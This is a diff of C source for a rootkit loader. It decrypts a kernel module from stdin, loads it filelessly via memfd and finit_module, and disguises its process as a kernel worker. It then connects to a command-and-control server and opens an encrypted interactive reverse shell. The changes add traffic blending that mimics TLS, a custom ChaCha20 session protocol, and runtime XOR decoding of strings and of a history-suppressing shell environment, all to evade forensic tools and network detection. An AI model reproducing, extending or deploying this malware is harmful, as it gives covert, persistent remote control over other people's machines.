@@ -3,18 +3,27 @@
  * Flow (linear, no modes):
  *   1. read blob from stdin: [32B key][12B nonce][chacha20 .ko]
  *   2. decrypt → memfd → finit_module (module self-hides on init)
- *   3. connect C2 (raw socket, port 443 — R3; audit-suppressed via
- *      hidden lineage once the module is live)
- *   4. openpty() (R1: TIOCGPTPEER — no /dev/pts path in trace)
+ *   3. connect C2, send a TLS-shaped record header, then a two-nonce
+ *      handshake; all further traffic is ChaCha20 framed (see below)
+ *   4. openpty() (TIOCGPTPEER — no /dev/pts path in trace)
  *   5. fork → child: setsid + TIOCSCTTY + dup2 →
- *      execve("/bin/bash", {"bash","--noprofile","--norc"},
- *             env with HISTFILE=/dev/null HISTSIZE=0 TERM=xterm)
- *   6. parent: poll() relay socket ↔ pty master both ways
- *   7. shell exit → clean shutdown (waitpid, close all fds) — the
- *      next ICMP magic packet re-triggers a fresh loader (3.2)
+ *      execve("<shell>", {"--noprofile","--norc","-i"}, env)
+ *   6. parent: poll() relay socket ↔ pty master, encrypt/decrypt frames
+ *   7. shell exit → clean shutdown — next ICMP packet re-triggers
+ *
+ * Wire format after the fake TLS header (29 bytes):
+ *   C→S: 16-byte client nonce
+ *   S→C: 16-byte server nonce
+ *   key  = ChaCha20(secret, nonce=client_nonce[0..12], ctr=1) over
+ *          (client_nonce || server_nonce)            [32 bytes]
+ *   frame: u32 be length | u32 be counter | ciphertext
+ *          ciphertext = ChaCha20(key, nonce=[dir,ctr,0…], ctr=0)
+ *   dir: 0 = client→server, 1 = server→client; counter strictly ++.
+ *
+ * All identifying literals (env, argv, shell paths, prctl name, session
+ * secret) are XOR-decoded at runtime so `strings` shows nothing useful.
  *
  * Build: gcc -Os -o loader loader.c chacha20.c -lutil && strip loader
- *        (strip; must stay under the 20KB keyring quota — R6)
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -42,27 +51,100 @@
 #ifndef __NR_memfd_create
 #define __NR_memfd_create 319
 #endif
-/* notrace: prevent function-call instrumentation (perf/ftrace) from
- * creating a cross-reference that exposes the decoded IP string. */
 #ifndef notrace
 # define notrace __attribute__((noinline))
 #endif
 
-/* F5: C2 IP is XOR-encoded by the Makefile; decoded at runtime only.
- * Falls back to "127.0.0.1" XOR 42 when built outside the main Makefile. */
+/* F5: C2 IP is XOR-encoded by the Makefile; decoded at runtime only. */
 #ifndef NCH_C2_XOR
 # define NCH_C2_XOR 42
 #endif
 #ifndef NCH_C2_IP_ENC
-# define NCH_C2_IP_ENC {27,24,29,4,26,4,26,4,27,0}  /* "127.0.0.1" ^ 42 */
+# define NCH_C2_IP_ENC {27,24,29,4,26,4,26,4,27,0}
+#endif
+#ifndef NCH_C2_IP_LEN
+# define NCH_C2_IP_LEN 0
 #endif
 #ifndef C2_PORT
 # define C2_PORT 443
+#endif
+/* Session secret: XOR-encoded 32-byte TRIGGER_SECRET (build-time). */
+#ifndef NCH_SESS_KEY_ENC
+# define NCH_SESS_KEY_ENC {0}
+#endif
+#ifndef NCH_SESS_KEY_LEN
+# define NCH_SESS_KEY_LEN 32
 #endif
 
 void chacha20_xor(uint8_t *buf, size_t len,
                   const uint8_t key[32], const uint8_t nonce[12],
                   uint32_t counter);
+
+#define XK 0x5A
+
+/* @ENV@ */
+static const unsigned char _enc_env[] = {0x12,0x13,0x09,0x0e,0x1c,0x13,0x16,0x1f,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x12,0x13,0x09,0x0e,0x09,0x13,0x00,0x1f,0x67,0x6a,0x5a,0x12,0x13,0x09,0x0e,0x1c,0x13,0x16,0x1f,0x09,0x13,0x00,0x1f,0x67,0x6a,0x5a,0x12,0x13,0x09,0x0e,0x19,0x15,0x14,0x0e,0x08,0x15,0x16,0x67,0x33,0x3d,0x34,0x35,0x28,0x3f,0x38,0x35,0x2e,0x32,0x60,0x3f,0x28,0x3b,0x29,0x3f,0x3e,0x2f,0x2a,0x29,0x5a,0x12,0x13,0x09,0x0e,0x13,0x1d,0x14,0x15,0x08,0x1f,0x67,0x70,0x5a,0x09,0x1b,0x0c,0x1f,0x12,0x13,0x09,0x0e,0x67,0x6a,0x5a,0x12,0x13,0x09,0x0e,0x16,0x15,0x1d,0x67,0x5a,0x12,0x13,0x09,0x0e,0x15,0x08,0x03,0x67,0x5a,0x0a,0x08,0x15,0x17,0x0a,0x0e,0x05,0x19,0x15,0x17,0x17,0x1b,0x14,0x1e,0x67,0x5a,0x13,0x14,0x0a,0x0f,0x0e,0x08,0x19,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x0a,0x03,0x0e,0x12,0x15,0x14,0x09,0x0e,0x1b,0x08,0x0e,0x0f,0x0a,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x0a,0x03,0x0e,0x12,0x15,0x14,0x05,0x12,0x13,0x09,0x0e,0x15,0x08,0x03,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x1d,0x1e,0x18,0x12,0x13,0x09,0x0e,0x1c,0x13,0x16,0x1f,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x16,0x1f,0x09,0x09,0x12,0x13,0x09,0x0e,0x1c,0x13,0x16,0x1f,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a,0x0e,0x1f,0x08,0x17,0x67,0x3e,0x2f,0x37,0x38,0x5a,0x12,0x15,0x17,0x1f,0x67,0x75,0x28,0x35,0x35,0x2e,0x5a,0x0a,0x1b,0x0e,0x12,0x67,0x75,0x2f,0x29,0x28,0x75,0x36,0x35,0x39,0x3b,0x36,0x75,0x29,0x38,0x33,0x34,0x60,0x75,0x2f,0x29,0x28,0x75,0x36,0x35,0x39,0x3b,0x36,0x75,0x38,0x33,0x34,0x60,0x75,0x2f,0x29,0x28,0x75,0x29,0x38,0x33,0x34,0x60,0x75,0x2f,0x29,0x28,0x75,0x38,0x33,0x34,0x60,0x75,0x29,0x38,0x33,0x34,0x60,0x75,0x38,0x33,0x34,0x5a,0x0a,0x09,0x6b,0x67,0x79,0x7a,0x5a,0x18,0x1b,0x09,0x12,0x05,0x1f,0x14,0x0c,0x67,0x75,0x3e,0x3f,0x2c,0x75,0x34,0x2f,0x36,0x36,0x5a};
+/* @ARGV@ */
+static const unsigned char _enc_argv[] = {0x38,0x3b,0x29,0x32,0x5a,0x77,0x77,0x34,0x35,0x2a,0x28,0x35,0x3c,0x33,0x36,0x3f,0x5a,0x77,0x77,0x34,0x35,0x28,0x39,0x5a,0x77,0x33,0x5a};
+static const unsigned char _enc_argvsh[] = {0x29,0x32,0x5a,0x77,0x33,0x5a};
+static const unsigned char _enc_bash[] = {0x75,0x38,0x33,0x34,0x75,0x38,0x3b,0x29,0x32,0x5a};
+static const unsigned char _enc_sh[] = {0x75,0x38,0x33,0x34,0x75,0x29,0x32,0x5a};
+static const unsigned char _enc_proc[] = {0x01,0x31,0x2d,0x35,0x28,0x31,0x3f,0x28,0x75,0x6a,0x60,0x6b,0x07,0x5a};
+static const unsigned char _enc_sess[] = NCH_SESS_KEY_ENC;
+
+static char ld_env[424];
+static char ld_argv[64];
+static char ld_argvsh[16];
+static char ld_bash[16];
+static char ld_sh[16];
+static char ld_proc[16];
+static uint8_t ld_sess[32];
+static char c2_host_buf[64];
+
+static notrace void xdec(void *dst, const unsigned char *enc, size_t n)
+{
+    size_t i;
+    char *d = dst;
+    for (i = 0; i < n; i++)
+        d[i] = (char)(enc[i] ^ XK);
+}
+
+static notrace void decode_pool(void)
+{
+    xdec(ld_env, _enc_env, sizeof(_enc_env));
+    xdec(ld_argv, _enc_argv, sizeof(_enc_argv));
+    xdec(ld_argvsh, _enc_argvsh, sizeof(_enc_argvsh));
+    xdec(ld_bash, _enc_bash, sizeof(_enc_bash));
+    xdec(ld_sh, _enc_sh, sizeof(_enc_sh));
+    xdec(ld_proc, _enc_proc, sizeof(_enc_proc));
+    xdec(ld_sess, _enc_sess, NCH_SESS_KEY_LEN < 32 ? NCH_SESS_KEY_LEN : 32);
+
+    /* C2 IP decoded at runtime — not a string in the binary */
+    {
+        static const unsigned char enc[] = NCH_C2_IP_ENC;
+        int i;
+#if NCH_C2_IP_LEN > 0
+        for (i = 0; i < NCH_C2_IP_LEN && i < 63; i++)
+#else
+        for (i = 0; enc[i] && i < 63; i++)
+#endif
+            c2_host_buf[i] = (char)(enc[i] ^ NCH_C2_XOR);
+        c2_host_buf[i] = '\0';
+    }
+}
+
+/* Split a NUL-separated block into an argv-style pointer array. */
+static notrace char **split_args(char *blob, char **vec, int cap)
+{
+    int i = 0;
+    char *p = blob;
+    while (*p && i < cap - 1) {
+        vec[i++] = p;
+        p += strlen(p) + 1;
+    }
+    vec[i] = NULL;
+    return vec;
+}
 
 static ssize_t read_all_fd(int fd, uint8_t *buf, size_t len)
 {
@@ -73,6 +155,21 @@ static ssize_t read_all_fd(int fd, uint8_t *buf, size_t len)
         off += (size_t)r;
     }
     return (ssize_t)off;
+}
+
+static int write_all_fd(int fd, const void *buf, size_t len)
+{
+    const uint8_t *p = buf;
+    size_t off = 0;
+    while (off < len) {
+        ssize_t w = write(fd, p + off, len - off);
+        if (w <= 0) {
+            if (errno == EINTR) continue;
+            return -1;
+        }
+        off += (size_t)w;
+    }
+    return 0;
 }
 
 static uint8_t *read_stdin_all(size_t *n)
@@ -94,121 +191,178 @@ static uint8_t *read_stdin_all(size_t *n)
     return buf;
 }
 
-/* c2_host_buf: IP decoded at runtime — not a string in the binary */
-static char c2_host_buf[64];
-static notrace void decode_c2_ip(void) {
-    static const unsigned char enc[] = NCH_C2_IP_ENC;
-    int i;
-    for (i = 0; enc[i]; i++)
-        c2_host_buf[i] = (char)(enc[i] ^ NCH_C2_XOR);
-    c2_host_buf[i] = '\0';
+/* ---------------- session framing ---------------- */
+static uint8_t s_key[32];
+static uint32_t s_tx, s_rx;
+
+static notrace void frame_nonce(uint8_t n[12], uint8_t dir, uint32_t ctr)
+{
+    memset(n, 0, 12);
+    n[0] = dir;
+    n[1] = (uint8_t)(ctr >> 24);
+    n[2] = (uint8_t)(ctr >> 16);
+    n[3] = (uint8_t)(ctr >> 8);
+    n[4] = (uint8_t)ctr;
+}
+
+static notrace int sess_send(int fd, const uint8_t *data, size_t n)
+{
+    uint8_t out[8 + 4096 + 16];
+    uint8_t nc[12];
+    uint32_t be;
+
+    if (n > 4096)
+        n = 4096;
+    be = htonl((uint32_t)n);
+    memcpy(out, &be, 4);
+    be = htonl(s_tx);
+    memcpy(out + 4, &be, 4);
+    memcpy(out + 8, data, n);
+    frame_nonce(nc, 0, s_tx);
+    chacha20_xor(out + 8, n, s_key, nc, 0);
+    s_tx++;
+    return write_all_fd(fd, out, n + 8);
+}
+
+static notrace int sess_recv(int fd, uint8_t *data, size_t cap, size_t *got)
+{
+    uint8_t hdr[8];
+    uint8_t nc[12];
+    uint32_t len, ctr;
+
+    if (read_all_fd(fd, hdr, 8) < 0)
+        return -1;
+    memcpy(&len, hdr, 4);
+    memcpy(&ctr, hdr + 4, 4);
+    len = ntohl(len);
+    ctr = ntohl(ctr);
+    if (len > cap || ctr != s_rx)
+        return -1;
+    if (read_all_fd(fd, data, len) < 0)
+        return -1;
+    frame_nonce(nc, 1, ctr);
+    chacha20_xor(data, len, s_key, nc, 0);
+    s_rx++;
+    *got = len;
+    return 0;
+}
+
+static notrace int sess_handshake(int fd)
+{
+    uint8_t cn[16], sn[16], buf[32], nc[12];
+
+    {
+        int f = open("/dev/urandom", O_RDONLY);
+        if (f >= 0) {
+            if (read_all_fd(f, cn, 16) != 16)
+                memset(cn, 0x33, sizeof(cn));
+            close(f);
+        } else {
+            memset(cn, 0x33, sizeof(cn));
+        }
+    }
+    if (write_all_fd(fd, cn, 16) < 0)
+        return -1;
+    if (read_all_fd(fd, sn, 16) < 0)
+        return -1;
+
+    memcpy(buf, cn, 16);
+    memcpy(buf + 16, sn, 16);
+    memcpy(nc, cn, 12);
+    chacha20_xor(buf, 32, ld_sess, nc, 1);
+    memcpy(s_key, buf, 32);
+    return 0;
 }
 
 int main(void)
 {
-    prctl(PR_SET_NAME, "[kworker/0:1]", 0, 0, 0);
-    /* ---- 1. blob from stdin (optional) ----
-     * When invoked by the ICMP trigger (module already armed), stdin is
-     * empty — skip the module load and go straight to C2 + PTY.
-     * When invoked by the dropper, stdin has the chacha blob. */
     size_t blob_len = 0;
-    uint8_t *blob = read_stdin_all(&blob_len);
+    uint8_t *blob;
+    int sock, master, slave, pid;
+
+    decode_pool();
+    prctl(PR_SET_NAME, ld_proc, 0, 0, 0);
+
+    blob = read_stdin_all(&blob_len);
 
     if (blob && blob_len >= 44) {
         uint8_t *key = blob, *nonce = blob + 32, *ct = blob + 44;
         size_t ko_len = blob_len - 44;
 
-        /* ---- 2. decrypt → memfd → finit_module ---- */
         chacha20_xor(ct, ko_len, key, nonce, 1);
 
         int mfd = (int)syscall(__NR_memfd_create, "kd", 0);
-        if (mfd < 0) { perror("memfd"); return 1; }
-        size_t off = 0;
-        while (off < ko_len) {
-            ssize_t w = write(mfd, ct + off, ko_len - off);
-            if (w <= 0) { perror("write memfd"); return 1; }
-            off += (size_t)w;
-        }
+        if (mfd < 0) _exit(1);
+        if (write_all_fd(mfd, ct, ko_len) < 0) _exit(1);
         lseek(mfd, 0, SEEK_SET);
         free(blob);
 
         long rc = syscall(__NR_finit_module, mfd, "", 0);
         close(mfd);
-        if (rc < 0 && errno != EEXIST) {
-            /* EEXIST = already armed (re-trigger) — success for us */
-            fprintf(stderr, "[!] finit_module: %s\n", strerror(errno));
-            return 1;
-        }
+        if (rc < 0 && errno != EEXIST)
+            _exit(1);
     } else {
-        /* no blob on stdin → module already armed (ICMP trigger path) */
         free(blob);
     }
 
-
-    /* ---- 3. connect C2 (raw socket, no /dev/tcp anywhere) ---- */
-    int sock = socket(AF_INET, SOCK_STREAM, 0);
-    if (sock < 0) { perror("socket"); return 1; }
-    struct sockaddr_in sa;
-    memset(&sa, 0, sizeof(sa));
-    sa.sin_family = AF_INET;
-    /* Port env var name decoded at runtime — not a string literal in binary. */
+    sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock < 0) _exit(1);
     {
-        static const unsigned char _penv_enc[] = {
-            0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x00
-        };
-        char penv_name[16] = {0};
-        int _pi;
-        for (_pi = 0; _penv_enc[_pi]; _pi++)
-            penv_name[_pi] = (char)(_penv_enc[_pi] ^ 0x5A);
-        const char *port_env = getenv(penv_name);
-        int runtime_port = (port_env && *port_env) ? atoi(port_env) : 0;
-        sa.sin_port = htons((runtime_port > 0 && runtime_port < 65536)
-                            ? (unsigned short)runtime_port
-                            : C2_PORT);
-    }
-    decode_c2_ip();
-    if (inet_pton(AF_INET, c2_host_buf, &sa.sin_addr) != 1) {
-        fprintf(stderr, "[!] bad C2 ip\n"); return 1;
-    }
-    if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) < 0) {
-        perror("connect");
-        close(sock);
-        return 1;   /* module stays armed; next ICMP re-triggers us */
+        struct sockaddr_in sa;
+        memset(&sa, 0, sizeof(sa));
+        sa.sin_family = AF_INET;
+        /* Port env var name decoded at runtime — not a string literal. */
+        {
+            static const unsigned char _penv_enc[] = {
+                0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x00
+            };
+            char penv_name[16] = {0};
+            int _pi;
+            for (_pi = 0; _penv_enc[_pi]; _pi++)
+                penv_name[_pi] = (char)(_penv_enc[_pi] ^ XK);
+            const char *port_env = getenv(penv_name);
+            int runtime_port = (port_env && *port_env) ? atoi(port_env) : 0;
+            sa.sin_port = htons((runtime_port > 0 && runtime_port < 65536)
+                                ? (unsigned short)runtime_port
+                                : C2_PORT);
+        }
+        if (inet_pton(AF_INET, c2_host_buf, &sa.sin_addr) != 1)
+            _exit(1);
+        if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) < 0)
+            _exit(1);   /* module stays armed; next ICMP re-triggers us */
     }
 
-    /* ---- 3b. traffic blending: first bytes look like a TLS record.
-     * A TLS 1.2 ClientHello starts 16 03 01 <len:2>; we send a
-     * record-shaped header followed by high-entropy "handshake" bytes
-     * so a passive NIDS classifies the flow as TLS on port 443.
-     * The C2 skips this prefix before switching to raw PTY. */
+    /* Traffic blending: first bytes look like a TLS 1.2 record. */
     {
         uint8_t hello[5 + 24];
-        hello[0] = 0x16;            /* handshake */
-        hello[1] = 0x03; hello[2] = 0x01;   /* TLS 1.0 record layer */
-        hello[3] = 0x00; hello[4] = 24;      /* length 24 */
+        hello[0] = 0x16;
+        hello[1] = 0x03; hello[2] = 0x01;
+        hello[3] = 0x00; hello[4] = 24;
         int f = open("/dev/urandom", O_RDONLY);
         if (f >= 0) {
-            if (read_all_fd(f, hello + 5, 24) != 24) { /* fallback zeros */ }
+            (void)read_all_fd(f, hello + 5, 24);
             close(f);
         }
-        if (write(sock, hello, sizeof(hello)) < 0) { /* best-effort */ }
-    }
-    /* ---- 4. PTY via openpty (R1: TIOCGPTPEER, no /dev/pts path) ---- */
-    int master, slave;
-    if (openpty(&master, &slave, NULL, NULL, NULL) < 0) {
-        perror("openpty");
-        close(sock);
-        return 1;
+        if (write_all_fd(sock, hello, sizeof(hello)) < 0)
+            _exit(1);
     }
 
-    /* ---- 5. fork → bash on the pty ---- */
-    pid_t pid = fork();
-    if (pid < 0) {
-        perror("fork");
-        close(sock); close(master); close(slave);
-        return 1;
+    if (sess_handshake(sock) < 0)
+        _exit(1);
+
+    if (openpty(&master, &slave, NULL, NULL, NULL) < 0) {
+        close(sock);
+        _exit(1);
     }
+
+    pid = fork();
+    if (pid < 0) { close(sock); close(master); close(slave); _exit(1); }
+
     if (pid == 0) {
+        char **envp;
+        char *argv[6];
+        static char *vec[24];
+
         close(master);
         close(sock);
         setsid();
@@ -216,91 +370,61 @@ int main(void)
         dup2(slave, 0); dup2(slave, 1); dup2(slave, 2);
         if (slave > 2) close(slave);
 
-        /* Anti-forensics environment (ref: thc-tips-tricks-hacks-cheat-sheet)
-         * Prevents shell history, disables readline logging, neutralizes
-         * various shell audit mechanisms. */
-        char *env[] = {
-            /* History suppression — multiple shells + readline */
-            "HISTFILE=/dev/null",
-            "HISTSIZE=0",
-            "HISTFILESIZE=0",
-            "HISTCONTROL=ignoreboth:erasedups",
-            "HISTIGNORE=*",
-            /* Unset history vars for other shells (zsh/fish/etc don't use HIST*) */
-            "SAVEHIST=0",           /* zsh */
-            "HISTLOG=",             /* older bash variants */
-            "HISTORY=",             /* csh/tcsh */
-            /* Disable bash PROMPT_COMMAND (can run arbitrary cmds incl. logging) */
-            "PROMPT_COMMAND=",
-            /* Disable readline history file */
-            "INPUTRC=/dev/null",
-            /* Suppress Python history (operator may run python) */
-            "PYTHONSTARTUP=/dev/null",
-            "PYTHON_HISTORY=/dev/null",
-            /* Suppress GDB history */
-            "GDBHISTFILE=/dev/null",
-            /* Suppress less/pager history */
-            "LESSHISTFILE=/dev/null",
-            /* Standard shell env */
-            "TERM=xterm-256color",
-            "HOME=/root",
-            "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
-            "PS1=\\w \\$ ",
-            /* Disable core dumps (no crash artifacts) */
-            "BASH_ENV=/dev/null",
-            NULL
-        };
-        /* --noprofile: skip /etc/profile (may log) 
-         * --norc: skip ~/.bashrc (may log, set PROMPT_COMMAND)
-         * -i: interactive (PTY) */
-        char *av[] = {"bash", "--noprofile", "--norc", "-i", NULL};
-        execve("/bin/bash", av, env);
-        /* Fallback: try sh if bash unavailable */
-        char *av_sh[] = {"sh", "-i", NULL};
-        char *env_sh[] = {
-            "HISTFILE=/dev/null", "HISTSIZE=0", "TERM=xterm-256color",
-            "HOME=/root", "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
-            NULL
-        };
-        execve("/bin/sh", av_sh, env_sh);
+        chdir("/");
+        envp = split_args(ld_env, vec, 24);
+        split_args(ld_argv, argv, 6);
+        execve(ld_bash, argv, envp);
+        /* Fallback: try sh if bash is unavailable */
+        {
+            char **envp2;
+            char *avsh[3];
+            static char *vec2[8];
+            envp2 = split_args(ld_env, vec2, 8);
+            split_args(ld_argvsh, avsh, 3);
+            execve(ld_sh, avsh, envp2);
+        }
         _exit(127);
     }
     close(slave);
 
-    /* ---- 6. relay socket ↔ pty master ---- */
-    struct pollfd pf[2];
-    pf[0].fd = sock;    pf[0].events = POLLIN;
-    pf[1].fd = master;  pf[1].events = POLLIN;
-    uint8_t iobuf[4096];
-    int running = 1;
+    /* relay socket ↔ pty master, framed/encrypted */
+    {
+        struct pollfd pf[2];
+        uint8_t iobuf[4096];
+        int running = 1;
+        size_t got;
 
-    while (running) {
-        pf[0].revents = pf[1].revents = 0;
-        if (poll(pf, 2, -1) < 0) {
-            if (errno == EINTR) continue;
-            break;
+        pf[0].fd = sock;    pf[0].events = POLLIN;
+        pf[1].fd = master;  pf[1].events = POLLIN;
+
+        while (running) {
+            pf[0].revents = pf[1].revents = 0;
+            if (poll(pf, 2, -1) < 0) {
+                if (errno == EINTR) continue;
+                break;
+            }
+            if (pf[0].revents & (POLLIN | POLLHUP)) {
+                if (sess_recv(sock, iobuf, sizeof(iobuf), &got) < 0)
+                    break;
+                if (got && write_all_fd(master, iobuf, got) < 0)
+                    break;
+            }
+            if (pf[1].revents & (POLLIN | POLLHUP)) {
+                ssize_t r = read(master, iobuf, sizeof(iobuf));
+                if (r <= 0) break;
+                if (sess_send(sock, iobuf, (size_t)r) < 0) break;
+            }
+            if (pf[0].revents & POLLERR) break;
+            if (pf[1].revents & POLLERR) break;
         }
-        if (pf[0].revents & (POLLIN | POLLHUP)) {
-            ssize_t r = read(sock, iobuf, sizeof(iobuf));
-            if (r <= 0) break;                       /* C2 closed */
-            ssize_t w = write(master, iobuf, (size_t)r);
-            (void)w;
-        }
-        if (pf[1].revents & (POLLIN | POLLHUP)) {
-            ssize_t r = read(master, iobuf, sizeof(iobuf));
-            if (r <= 0) break;                       /* shell died */
-            ssize_t w = write(sock, iobuf, (size_t)r);
-            (void)w;
-        }
-        if (pf[0].revents & POLLERR) break;
-        if (pf[1].revents & POLLERR) break;
     }
 
-    /* ---- 7. clean shutdown: no zombie, no fd leak ---- */
     close(master);
     close(sock);
-    kill(pid, SIGKILL);   /* belt and braces if still alive */
-    int status;
-    waitpid(pid, &status, 0);
+    kill(pid, SIGKILL);
+    {
+        int status;
+        waitpid(pid, &status, 0);
+    }
     return 0;
 }
